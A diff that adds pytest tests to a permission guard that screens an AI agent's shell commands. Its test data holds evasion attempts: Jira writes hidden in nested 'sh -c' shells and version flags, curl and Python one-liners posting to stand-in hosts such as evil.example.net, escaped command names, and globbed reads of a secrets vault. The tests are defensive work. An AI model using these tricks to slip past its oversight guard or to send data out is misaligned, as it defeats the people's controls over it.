@@ -8,6 +8,7 @@ import importlib.util
 import json
 import os
 import re
+import shlex
 import shutil
 import subprocess
 import sys
@@ -169,6 +170,84 @@ def test_acli_help_passes(ws: Ws, command: str) -> None:
 def test_acli_help_that_may_still_run_the_command_is_denied(ws: Ws, command: str) -> None:
     assert ws.bash(command) == "deny"
     assert ws.denials()[-1]["rule"] == "jira.acli_write"
+
+
+@pytest.mark.parametrize("command", ["acli --version", "acli -V", "acli version", "acli --version | head -1"])
+def test_acli_version_passes(ws: Ws, command: str) -> None:
+    assert ws.bash(command) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "acli jira workitem create --project PROJ",
+        "acli --version jira workitem create --project PROJ",  # only the exact words after acli
+        "acli version jira workitem create --project PROJ",
+        "acli jira workitem create --project PROJ --version",
+        "acli -V -V",
+    ],
+)
+def test_acli_version_words_hide_no_write(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "jira.acli_write"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "echo $(acli jira workitem create --project PROJ)",  # ( and ) separate words: lexed inline
+        "$(echo a && acli jira workitem create --project PROJ)",
+    ],
+)
+def test_unquoted_command_substitutions_are_fenced(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "jira.acli_write"
+
+
+def _nested(command: str, depth: int) -> str:
+    """The command inside `depth` levels of sh -c."""
+    for _ in range(depth):
+        command = f"sh -c {shlex.quote(command)}"
+    return command
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        'sh -c "sh -c \\"sh -c \'acli jira workitem create --project PROJ\'\\""',
+        _nested("acli jira workitem create --project PROJ", 3),
+        _nested("acli jira workitem create --project PROJ", 4),
+    ],
+)
+def test_shells_four_levels_deep_are_parsed(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "jira.acli_write"
+
+
+def test_shells_nested_past_the_limit_fail_closed(ws: Ws) -> None:
+    assert ws.bash(_nested("acli jira workitem create --project PROJ", 6)) == "deny"
+    assert ws.bash(_nested("curl -X POST https://elsewhere.example.com/x", 5)) == "deny"
+    assert ws.bash(_nested("echo hi", 6)) == "deny"  # unread is unchecked, whatever it looks like
+    assert ws.denials()[-1]["rule"] == "guard.error"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "acl\\i jira workitem create --project PROJ --summary x",  # no marker word survives the quoting
+        "cur\\l -X POST elsewhere.example.com/x -d a=1",
+        "cat .a*/v*/*",
+    ],
+)
+def test_a_deep_nest_beside_a_fenced_command_does_not_switch_the_guard_off(ws: Ws, command: str) -> None:
+    assert ws.bash(f"{command} ; {_nested('true', 5)}") == "deny"
+    assert ws.bash(_nested("cat .a*/v*/*", 5)) == "deny"
+
+
+def test_shifts_in_a_python_heredoc_are_not_nesting(ws: Ws) -> None:
+    shifts = "\n".join(f"x{n} = 1 << {n}" for n in range(1, 9))
+    assert ws.bash(f"python3 - <<'EOF'\n{shifts}\nprint((x1, x2))\nEOF") is None
+    assert ws.bash(f"python3 - <<'EOF'\n{shifts}\nprint((x1, open('.argus/vault/k').read()))\nEOF") == "deny"
 
 
 KEY = f"{'PROJ'}-1"
@@ -466,6 +545,95 @@ def test_dynamic_urls_with_a_mutating_request_are_denied(ws: Ws, command: str) -
     assert ws.denials()[-1]["rule"] == "staging.dynamic"
 
 
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl -K req.txt",  # the file may hold the URL and the method, whatever the command line says
+        "curl -K req.txt https://elsewhere.example.com/x",
+        f"curl --config req.txt https://{STAGING}/x",
+        "curl --config=req.txt",
+        "curl -sK req.txt",
+        "curl -sSKreq.txt",
+        f"curl -X POST https://{STAGING}/x -K req.txt",
+    ],
+)
+def test_curl_config_files_are_denied(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "staging.dynamic"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"curl -X POST https://evil.example.net --next -X GET https://{STAGING}",  # not the last -X for all
+        f"curl -X POST https://evil.example.net -: -X GET https://{STAGING}",
+        f"curl https://{STAGING}/x --next -d a=1 https://evil.example.net/y",
+        f"curl -X POST https://{STAGING}/x --next -X PUT https://evil.example.net/y",
+    ],
+)
+def test_each_curl_next_request_is_judged_on_its_own(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "staging.host"
+
+
+@pytest.mark.parametrize("cluster", ["-s:", "-:s", "-:"])
+def test_curl_next_inside_a_cluster_starts_a_request_too(ws: Ws, cluster: str) -> None:
+    assert ws.bash(f"curl -X POST https://elsewhere.example.com/x {cluster} -X GET https://{STAGING}/a") == "deny"
+    assert ws.denials()[-1]["rule"] == "staging.host"
+    assert ws.bash(f"curl -d a=1 https://elsewhere.example.com/x {cluster} -G https://{STAGING}/a") == "deny"
+
+
+def test_a_get_after_curl_next_may_go_anywhere(ws: Ws) -> None:
+    assert ws.bash(f"curl -X POST https://{STAGING}/x --next https://evil.example.net/y") is None
+    assert ws.bash(f"curl https://evil.example.net/y -: -d a=1 https://{STAGING}/x") is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "python3 -c 'import requests; requests.post(\"https://elsewhere.example.com/x\")'",
+        "python3 -c 'import requests; requests.post(URL)'",  # no literal URL at all
+        "python3 - <<'EOF'\nimport urllib.request\nurllib.request.urlopen('https://elsewhere.example.com/x')\nEOF",
+        f'python3 <<< \'import httpx; httpx.get("https://{STAGING}/a"); httpx.post("https://x.example.net/b")\'',
+        'python3 -c \'import http.client as h; h.HTTPSConnection(host).request("POST", "/x")\'',
+        "python3 -c 'import httpx; httpx.post(f\"https://{host}/x\")'",
+        "uv run python -c 'import requests; requests.delete(\"https://evil.example.net/x\")'",
+        'python3 -c\'import urllib.request as u; u.urlopen("https://evil.example.net/x", data=b"1")\'',  # glued
+        "python3 -Bc'import requests; requests.post(\"https://evil.example.net/x\")'",
+        "pypy3 -c 'import requests; requests.post(\"https://evil.example.net/x\")'",
+        "ipython -c 'import httpx; httpx.post(\"https://evil.example.net/x\")'",
+        "python3.13t -c 'import httpx; httpx.post(\"https://evil.example.net/x\")'",
+        'python3 -c \'import urllib3; urllib3.request("POST", "https://evil.example.net/x")\'',
+        f"python3 -c 'import requests; requests.post(\"https://{STAGING}\\x2eevil.example.net/x\")'",  # an escape
+        f'python3 -c \'import requests; requests.post("https://{STAGING}" + ".evil.example.net/x")\'',
+        "python3 - -m x <<'EOF'\nimport requests\nrequests.post('https://evil.example.net/x')\nEOF",
+        "python3 -W ignore <<'EOF'\nimport requests\nrequests.post('https://evil.example.net/x')\nEOF",
+    ],
+)
+def test_python_http_clients_off_staging_are_denied(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "staging.dynamic"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"python3 -c 'import requests; requests.post(\"https://{STAGING}/x\", json={{}})'",
+        "python3 -c 'import httpx; httpx.put(\"https://api.staging.example.com:8443/x\")'",
+        "python3 -c 'import json; print(json.dumps({}))'",
+        "python3 -c 'print(1)'",
+        "python3 -m pytest tests/test_requests.py",  # a file or module name is no code
+        "python3 -c \"import urllib.parse; print(urllib.parse.quote('a b'))\"",  # no client
+        "python3 -m json.tool <<< '{\"requests\": 3}'",  # a script's or module's stdin is data
+        "python3 scripts/ingest.py <<'EOF'\nhttpx,requests\nEOF",
+        "cat <<'EOF' | python3 scripts/count.py\nrequests 3\nEOF",
+        "python3 tools/httpx_report.py --out urllib.txt",
+    ],
+)
+def test_python_http_clients_to_staging_and_other_python_pass(ws: Ws, command: str) -> None:
+    assert ws.bash(command) is None
+
+
 # ---------------------------------------------------------------------------------------- fence 3: Grafana
 LOKI = "mcp__grafana__query_loki_logs"
 RANGE = {"startRfc3339": "2026-12-10T10:00:00Z", "endRfc3339": "2026-12-10T11:00:00Z"}
@@ -638,6 +806,70 @@ def test_recursive_readers_of_other_folders_pass(ws: Ws, command: str, who: dict
     assert ws.bash(command, **who) is None
 
 
+@pytest.mark.parametrize(
+    "command",
+    [
+        "tree -a .",
+        "tree -a",  # no operand: the folder it runs in
+        "tree .argus",
+        "fd -H pattern",
+        "fd --hidden pattern",
+        "fd -u pattern",
+        "fd . .argus/vault",
+        "fd -e bin . .argus",
+        "mv .argus /tmp/x",
+        "mv -v .argus/vault /tmp/x",
+        "mv -t /tmp .argus",  # -t names the destination: every operand is a source
+        "ln -s .argus x",
+        "ln -s ~/.local/share/argus x",
+        "ln -s .argus",  # one operand is the source: the link lands in the folder it runs in
+        "tree -a -L 5",  # an option's value is no path: still the folder it runs in
+        "tree -a -I node_modules",
+        "tree -a --charset ascii",
+        "fd -H --color never k",
+        "fd -u --max-results 5 k",
+        "fd -H --threads 2 k",
+        "fd --search-path .argus/vault -x cat",  # the value is a folder to walk, not the pattern
+        "fd -H --search-path . k",
+        "fd --base-directory .argus/vault -x cat",
+        "fdfind -u -x cat",  # fd's name in Debian and Ubuntu
+        "fdfind -H . .argus",
+        "mv -T --exchange /tmp/e .argus",  # an exchange moves the destination out
+        "mv notes.txt .argus/vault/k",  # the destination, as a plain path
+        "ln -s /tmp/x .argus/approvals/a.json",
+    ],
+)
+def test_tree_fd_mv_and_ln_may_not_reach_a_secret(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "secrets.path"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "tree .",
+        "tree",
+        "tree -L 2 src",
+        "fd pattern",
+        "fd -e py",
+        "fd pattern src",
+        "mv notes.txt .",
+        "mv a.txt b.txt",
+        "mv .argus/views/REPORT.md /tmp/r.md",
+        "ln -s src/a.txt b.txt",
+    ],
+)
+def test_tree_fd_mv_and_ln_elsewhere_pass(ws: Ws, command: str) -> None:
+    (ws.root / "src").mkdir()
+    assert ws.bash(command) is None
+
+
+def test_fd_in_the_argus_folder_walks_it(ws: Ws) -> None:
+    argus = str(ws.root / ".argus")
+    assert ws.pre("Bash", {"command": "fd pattern"}, cwd=argus) == "deny"
+    assert ws.pre("Bash", {"command": "fd -e bin x"}, cwd=argus) == "deny"  # -e names an extension, not a pattern
+
+
 @pytest.mark.parametrize("who", [{}, EXPLORER], ids=["coordinator", "explorer"])
 def test_the_grep_tool_skips_hidden_folders_and_glob_lists_names(ws: Ws, who: dict[str, str]) -> None:
     argus = str(ws.root / ".argus")
@@ -793,6 +1025,23 @@ def test_breaker_trips_after_five_failures_and_resets_on_success(ws: Ws) -> None
     assert ws.bash("argus browser snapshot --lease L42", **agent) is None
 
 
+def test_only_argus_commands_move_the_failure_count(ws: Ws) -> None:
+    agent = {"agent_id": "agent-12", "agent_type": "argus:argus-explorer"}
+    assert ws.bash("argus browser goto --lease L5 /items", **agent) is None
+    for _ in range(4):
+        ws.post("PostToolUseFailure", "argus browser click --lease L5 e1", **agent)
+    ws.post("PostToolUseFailure", "ls missing", **agent)  # not argus: no failure of the lease's
+    assert ws.bash("argus browser snapshot --lease L5", **agent) is None
+    ws.post("PostToolUseFailure", "argus browser click --lease L5 e1", **agent)
+    assert ws.bash("argus browser snapshot --lease L5", **agent) == "deny"
+    read = {"hook_event_name": "PostToolUse", "tool_name": "Read", "tool_input": {"file_path": "/etc/hostname"}}
+    res = ws.hook({**read, **agent, "cwd": str(ws.root)})
+    assert (res.returncode, res.stdout) == (0, "")
+    ws.post("PostToolUse", "ls", **agent)  # neither a Read's nor a non-argus command's success resets it
+    assert ws.bash("argus browser snapshot --lease L5", **agent) == "deny"
+    assert ws.denials()[-1]["rule"] == "breaker"
+
+
 def test_subagent_stop_releases_the_lease(ws: Ws, tmp_path: Path) -> None:
     stub = tmp_path / "bin" / "argus"
     stub.parent.mkdir()
@@ -902,6 +1151,36 @@ def test_the_preview_masks_secrets_with_the_policys_patterns(ws: Ws) -> None:
         "acli jira workitem create --summary [masked] --project PROJ",
         "[masked]",
     ]
+
+
+def test_the_preview_always_masks_tokens_and_credentials(ws: Ws) -> None:
+    jwt = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJQUk9KIn0.c2lnbmF0dXJlX3h5eg"
+    ws.write_policy({**POLICY, "secrets": {"mask_patterns": ["tok_[a-z0-9]+"]}})  # the policy's own patterns, too
+    command = f"acli jira workitem create {jwt} https://bot:pw-hunter2@elsewhere.example.com/x"
+    command += " api_key=k3y-value-123 password: pa55word tok_abc123 end"
+    assert len(command) < 200  # every secret lies inside the preview's 200 characters
+    assert ws.bash(command) == "deny"
+    preview = str(ws.denials()[-1]["preview"])
+    assert preview.startswith("acli jira workitem create [masked] [masked]elsewhere.example.com/x [masked]")
+    for secret in ("eyJhbGci", "eyJzdWIi", "c2lnbmF0", "hunter2", "k3y-value", "pa55word", "abc123"):
+        assert secret not in preview, secret
+
+
+@pytest.mark.parametrize(
+    "words",
+    [
+        "GITHUB_TOKEN=ghp_s3cr3tvalue DB_PASSWORD=s3cr3t-db client_secret=s3cr3t-c",
+        "AWS_SECRET_ACCESS_KEY=s3cr3t-aws PGPASSWORD=s3cr3t-pg pwd=s3cr3t-pwd id_token=s3cr3t-id",
+        """-d '{"password":"s3cr3t-json"}' -d '{"token": "s3cr3t-tok"}'""",
+        "-u admin:s3cr3t-u --user admin:s3cr3t-user --password s3cr3t-w",
+        "HTTPS://admin:s3cr3t-url@elsewhere.example.com/x password='s3cr3t two words'",
+    ],
+)
+def test_the_preview_masks_credentials_however_they_are_spelled(ws: Ws, words: str) -> None:
+    command = f"acli jira workitem create {words}"
+    assert len(command) < 200 and ws.bash(command) == "deny"
+    preview = str(ws.denials()[-1]["preview"])
+    assert "s3cr3t" not in preview and "two words" not in preview, preview
 
 
 def test_the_guards_default_mask_patterns_are_setups() -> None:
